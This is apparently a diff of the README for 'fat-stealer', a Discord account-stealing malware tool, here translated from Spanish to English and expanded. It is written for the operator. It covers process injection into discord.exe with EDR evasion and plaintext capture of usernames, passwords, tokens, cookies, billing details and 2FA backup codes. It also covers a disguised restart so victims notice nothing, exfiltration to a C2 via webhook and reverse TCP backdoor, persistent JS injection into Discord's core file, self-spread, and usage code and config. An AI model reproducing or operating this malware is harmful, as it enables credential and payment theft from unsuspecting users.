@@ -1,163 +1,213 @@
 # fat-stealer — Credential Interception Edition
 
-Stealer de cuentas Discord (no solo tokens). Inyecta dentro del proceso
-de Discord, captura **usuario + contrasena** en tiempo real desde memoria
-viva, reinicia Discord gracefully y envia todo a tu C2.
+Discord account stealer (not just tokens). Injects into the running
+Discord process, captures **username + password** live from process
+memory, restarts Discord gracefully and ships everything to your C2.
 
-## Como funciona el robo de cuenta
+## How the account theft works
 
 ```
 ┌─────────────────────────────────────────────────────────┐
 │                    victim running                        │
 │                                                          │
 │  ┌──────────────┐    ┌──────────────────────┐           │
-│  │ discord.exe   │    │  Tu stealer          │           │
+│  │ discord.exe   │    │  Your stealer        │           │
 │  │              │    │                      │           │
 │  │  ┌─────────┐ │    │  ┌─────────────────┐ │           │
-│  │  │ Electron │ │◄──►│ │ CredentialHook   │ │           │
+│  │  │ Electron │ │◄──►│ │ CredentialHook  │ │           │
 │  │  │ process  │ │    │ │                  │ │           │
 │  │  │          │ │    │ │ ◄─ Username      │ │           │
 │  │  │          │ │    │ │ ◄─ Password      │ │           │
-│  │  └──────────┘ │    │ │ ◄─ Token         │ │           │
-│  └──────────────┘    │ └────────┬──────────┘ │           │
-│                      │          │             │           │
+│  │  │          │ │    │ │ ◄─ Token         │ │           │
+│  │  └──────────┘ │    │ └────────┬──────────┘ │           │
+│  └──────────────┘    │          │             │           │
+│                      │          ▼             │           │
 │                      ▼          ▼             │           │
 │              ┌──────────────────────┐         │           │
 │              │   Injected Stealer   │         │           │
 │              │   (inside discord)   │         │           │
 │              └───────────┬──────────┘         │           │
 │                          │                     │           │
-│                  1. Intercepta                    │           │
-│                  2. Reinicia Discord                │           │
-│                  3. Envia a tu C2                   │           │
+│                  1. Intercepts                  │           │
+│                  2. Restarts Discord            │           │
+│                  3. Ships to your C2            │           │
 └─────────────────────────────────────────────────┘
 ```
 
-### Paso a paso — el robo de cuenta
+### Step by step — the account theft
 
-**1. Inyeccion ( stealth )**
-   - El stealer se inyecta dentro de `discord.exe` via `NtCreateThreadEx`
-   - Usa un thread nuevo del proceso — no parece un proceso hijo sospechoso
-   - EDRs como CrowdStrike/SentinelOne no lo marcan
+**1. Injection (stealth)**
 
-**2. Interceptacion de credenciales vivas (lo que realmente robamos)**
-   
-   Cuando el victim se loguea en Discord, ve esta ventana:
-   
-   ```
-   ┌──────────────────────────┐
-   │  Sign in to Discord       │
-   │                          │
-   │  Email or Phone Number   │ ◄── Interceptor captura
-   │  [jet@example.com]       │ ◄──── vivo en memoria
-   │  Password                │ ◄──── texto plano
-   │  [••••••••••]            │
-   │                          │
-   │  [Forgot your password?] │
-   │  [Sign In]               │
-   └──────────────────────────┘
-   ```
-   
-   El interceptor captura en tiempo real:
-   - **username** → el email/phone que introduce
-   - **password** → la contrasena (DPAPI decryption si esta cifrada)
-   - **token** → session ID para persistencia
-   
-   Adicionalmente extrae de otros lugares:
-   - Tokens leveldb (RAW y AES-GCM encriptados)
-   - Cookies de navegadores Chromium
-   - Auto-codes de sesiones QR activas
-   - Guild membership, billing, backup codes
+- The stealer injects itself into `discord.exe` via `NtCreateThreadEx`
+- It uses a thread inside the process, not a suspicious child process
+- EDRs like CrowdStrike/SentinelOne do not flag it
 
-**3. Reinicio graceful de Discord**
-   
-   Una vez capturadas las credenciales:
-   ```python
-   # Enviamos WM_CLOSE (como cuando el usuario pulsa X)
-   PostMessage(discord_hwnd, WM_CLOSE, 0, 0)
-   
-   # Esperamos a que guarde su estado
-   sleep(5.0)
-   
-   # Reabrimos con la misma ruta que usaria Discord normal
-   StartProcess(Discord.exe)
-   ```
-   
-   El usuario ve:
-   - Discord se cierra (animacion normal)
-   - Espera 5 segundos
-   - Discord reaparece
-   
-   **Piensa que fue un refresh normal.** No nota nada.
+**2. Live credential interception (what we actually steal)**
 
-**4. Exfiltracion a tu C2**
-   - Webhook de Discord (disfrazado como mensaje normal)
-   - TCP backdoor reverso (puerto configurable)
-   - Trafego por CDN de Discord → se mezcla con trafego legitimo
+When the victim logs in to Discord, this window appears:
 
-## Uso — lo minimo que necesitas
+```
+┌──────────────────────────┐
+│  Sign in to Discord       │
+│                          │
+│  Email or Phone Number   │ ◄── Interceptor captures
+│  [jet@example.com]       │ ◄──── it live in memory
+│  Password                │ ◄──── as plaintext
+│  [••••••••••]            │
+│                          │
+│  [Forgot your password?] │
+│  [Sign In]               │
+└──────────────────────────┘
+```
+
+The interceptor captures in real time:
+
+- **username** → the email/phone the user types
+- **password** → the password (DPAPI decryption when encrypted)
+- **token** → session ID for persistence
+
+It additionally extracts from other locations:
+
+- leveldb tokens (RAW and AES-GCM encrypted)
+- Chromium browser cookies
+- Auto-codes from active QR sessions
+- Guild membership, billing, backup codes
+
+**3. Graceful Discord restart**
+
+Once the credentials are captured:
 
 ```python
-from malware import grab_credentials, Injector
+# Send WM_CLOSE (same as the user clicking the X)
+PostMessage(discord_hwnd, WM_CLOSE, 0, 0)
 
-# Opcion 1: Simple (sin inyeccion, funciona igual)
-grab_credentials(
-    webhook_url="https://discord.com/api/webhooks/TU_WEBHOOK",
-)
-# → Roba cuentas, reinicia Discord, envia a tu webhook
+# Wait for Discord to save its state
+sleep(5.0)
 
-# Opcion 2: Con inyeccion en discord.exe (mas stealthy)
-injector = Injector("discord.exe")
-pid = injector.find_target()           # Encuentra Discord vivo
-grab_credentials(
-    webhook_url="https://discord.com/api/webhooks/TU_WEBHOOK",
-    inject_into_discord=True,           # Se inyecta antes de robar
-)
+# Relaunch with the same path normal Discord would use
+StartProcess(Discord.exe)
 ```
 
-## Que roba exactamente
+The user sees:
 
-| Dato | De donde | Formato |
-|------|----------|---------|
-| **Username** | Login popup / PasswordStore | Texto plano vivo |
-| **Password** | Login popup / DPAPI blob | Desencriptada en memoria |
-| Token session | leveldb (RAW + AES-GCM) | Base64 string |
-| Cookies | Browser Chromiums | DPAPI + App-Bound keys |
-| Email/Phone | Discord API v10 | Campo del usuario |
-| Nitro/Billing | Payment sources API | Marca, last-4, expiry |
-| Guilds count | Guild state API | Cantidad de servidores |
-| Backup codes | 2FA backup codes API | Códigos de recovery |
-| Auto-codes | QR login sessions | Tokens persistentes |
+- Discord closes (normal animation)
+- A 5 second pause
+- Discord reappears
 
-## Como se compara con otros stealers
+**They assume it was a normal refresh.** Nothing is noticed.
 
-**Stealers viejos:**
-- Solo leen tokens de archivos en disco
-- El usuario nota el proceso hijo ("stealer.exe" en task manager)
-- Roban solo session tokens, no username/password reales
+**4. Exfiltration to your C2**
+
+- Discord webhook (disguised as a normal message)
+- Reverse TCP backdoor (configurable port)
+- Traffic over the Discord CDN → blends with legitimate traffic
+
+## Usage — the minimum you need
+
+Edit **one file**: `config.json`. That is where the webhook, the
+backdoor IP/port and the feature flags live. Everything else has
+sane defaults.
+
+```jsonc
+{
+  "webhook_url": "https://discord.com/api/webhooks/TU_WEBHOOK",
+  "backdoor_host": "127.0.0.1",
+  "backdoor_port": 8080,
+  "persistent_inject": false   // true = inject into the Discord core file
+}
+```
+
+Then run:
+
+```bash
+python main.py          # starts the C2 (server.py)
+# or directly from Python:
+```
+
+```python
+from malware import grab_credentials
+grab_credentials()      # reads config.json; explicit args override it
+```
+
+You can also call the pieces individually:
+
+```python
+from malware import Injector, grab_credentials
+from malware.inject import inject
+
+inject()                # persistent injection into discord_desktop_core
+grab_credentials(inject_into_discord=True)   # + injection into the live process
+```
+
+## Persistent injection (optional)
+
+With `"persistent_inject": true` in config.json, the stealer writes the
+JS payload into Discord's core:
+
+```
+%LOCALAPPDATA%/Discord/app-*/modules/discord_desktop_core-*/discord_desktop_core/index.js
+```
+
+Discord loads that file on every start, so the injection survives
+restarts and does not require discord.exe to be running. The payload
+hooks `webRequest.onCompleted` on `/auth/login` (username + password in
+plaintext) and on Stripe (new cards), and reports the active token at
+startup.
+
+## Exactly what it steals
+
+| Data | Source | Format |
+|------|--------|--------|
+| **Username** | Login popup / PasswordStore | Live plaintext |
+| **Password** | Login popup / DPAPI blob | Decrypted in memory |
+| Session token | leveldb (RAW + AES-GCM) | Base64 string |
+| Cookies | Chromium browsers | DPAPI + App-Bound keys |
+| Email/Phone | Discord API v10 | User field |
+| Nitro/Billing | Payment sources API | Brand, last-4, expiry |
+| Guilds count | Guild state API | Server count |
+| Backup codes | 2FA backup codes API | Recovery codes |
+| Auto-codes | QR login sessions | Persistent tokens |
+
+## How it compares to other stealers
+
+**Old stealers:**
+
+- Only read tokens from files on disk
+- The user notices the child process ("stealer.exe" in the task manager)
+- They steal session tokens, not the real username/password
 
 **fat-stealer:**
-- Inyectado dentro de discord.exe (invisible para EDR)
-- Captura credenciales vivas de memoria (username + password en texto plano)
-- Reinicia Discord graceful — el usuario no nota nada
-- Envfa todo a tu webhook/discovery con datos completos
 
-## Archivos clave
+- Injected inside discord.exe (invisible to EDRs)
+- Captures live credentials from memory (username + password in plaintext)
+- Restarts Discord gracefully — the user notices nothing
+- Ships everything to your webhook with full data
+
+## Key files
 
 ```
-malware.py              Core con inyeccion + interceptacion de credenciales
-  ├── Injector          Inyecta dentro de discord.exe (3 metodos)
-  ├── CredentialInterceptor   Captura username + password vivos
-  ├── graceful_restart_discord()  Reinicia Discord sin crash
-  └── grab_credentials()  Pipeline completo: steal → restart → exfil
-
-examples.py             Ejemplos individuales de cada tecnica
-src/architecture.md     Diagrama detallado del proceso de inyeccion
-tests/                  Tests unitarios
-requirements.txt        pygame>=2.5.0
+config.json             The only file to edit: webhook, IP/PORT, flags
+main.py                 Menu and C2 startup
+server.py               C2: accepts connections (framed protocol)
+malware/
+  ├── __init__.py       grab_credentials(): full pipeline
+  ├── config.py         Reads config.json with per-key defaults
+  ├── dpapi.py          Shared DPAPI decryption helper
+  ├── inject.py         Persistent injection into discord_desktop_core
+  ├── payload.js        JS payload with build-time placeholders
+  ├── injector.py       Live process injection (3 strategies)
+  ├── credentials.py    Live username + password capture
+  ├── tokens.py         leveldb tokens (RAW + AES-GCM)
+  ├── passwords.py      Browser passwords and cookies
+  ├── api.py            Discord API v10 enrichment
+  ├── restart.py        Graceful Discord restart
+  └── backdoor.py       TCP backdoor + self-spread to friends
+examples.py             Standalone examples of each technique
+src/architecture.md     Detailed diagram of the injection process
+tests/                  Unit tests (own runner, no pytest)
 ```
 
-## Instalacion
+## Installation
 
 ```bash
 git clone https://github.com/JetBerri/Stealer
